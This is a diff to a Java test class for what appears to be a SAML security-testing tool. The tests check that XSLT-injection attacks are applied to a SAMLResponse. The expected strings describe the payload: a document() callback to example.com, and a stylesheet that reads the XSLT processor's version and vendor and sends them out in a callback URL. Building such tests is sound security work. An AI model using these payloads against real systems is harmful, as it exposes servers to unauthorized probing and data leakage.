@@ -88,7 +88,45 @@ public class ApplyXsltTest {
             var analysis = SamlMessageAnalyzer.analyze(request, "SAMLRequest", "SAMLResponse");
             var body = request.parameterValue("SAMLResponse", HttpParameterType.BODY);
             var decodedSamlMessage = SamlMessageDecoder.getDecodedSAMLMessage(body, analysis.isWSSMessage(), analysis.isWSSUrlEncoded());
-            return new TestResult(true, decodedSamlMessage.message(), null);
+            var xsltMessage = decodedSamlMessage.message();
+            success = xsltMessage.contains("<ds:Transform Algorithm=\"http://www.w3.org/TR/1999/REC-xslt-19991116\">")
+                    && xsltMessage.contains("<xsl:stylesheet version=\"1.0\"")
+                    && xsltMessage.contains("document('https://example.com/xslt-callback.xml')");
+            return new TestResult(success, xsltMessage, null);
+        } catch (Exception exc) {
+            return new TestResult(false, null, exc);
+        }
+    }
+
+    @TestOrder.Order(5)
+    public TestResult canApplyProcessorDetailsXsltAttack() throws Exception {
+        try {
+            var certificateTab = new CertificateTab();
+            var certificateTabController = new CertificateTabController(certificateTab);
+            var samlTabController = new SamlTabController(true, certificateTabController);
+            var request = HttpRequest.httpRequest(rawRequest);
+            var requestResponse = HttpRequestResponse.httpRequestResponse(request, null);
+            samlTabController.setRequestResponse(requestResponse);
+            samlTabController.applyXSLT("https://example.com/", SamlTabController.XsltAttack.PROCESSOR_DETAILS_CALLBACK);
+
+            var success = SamlTabController.XSLT_CONTENT_APPLIED.equals(samlTabController.getInfoMessageText());
+            if (!success) {
+                return new TestResult(false, samlTabController.getInfoMessageText(), null);
+            }
+
+            request = samlTabController.getRequest();
+            var analysis = SamlMessageAnalyzer.analyze(request, "SAMLRequest", "SAMLResponse");
+            var body = request.parameterValue("SAMLResponse", HttpParameterType.BODY);
+            var decodedSamlMessage = SamlMessageDecoder.getDecodedSAMLMessage(body, analysis.isWSSMessage(), analysis.isWSSUrlEncoded());
+            var xsltMessage = decodedSamlMessage.message();
+            success = xsltMessage.contains("<ds:Transform Algorithm=\"http://www.w3.org/TR/1999/REC-xslt-19991116\">")
+                    && xsltMessage.contains("<xsl:stylesheet version=\"1.0\"")
+                    && xsltMessage.contains("system-property('xsl:version')")
+                    && xsltMessage.contains("system-property('xsl:vendor')")
+                    && xsltMessage.contains("system-property('xsl:vendor-url')")
+                    && xsltMessage.contains("concat('https://example.com/', 'version-'")
+                    && xsltMessage.contains("'/vendor-url-', $safeVendorUrl, '.xml'");
+            return new TestResult(success, xsltMessage, null);
         } catch (Exception exc) {
             return new TestResult(false, null, exc);
         }
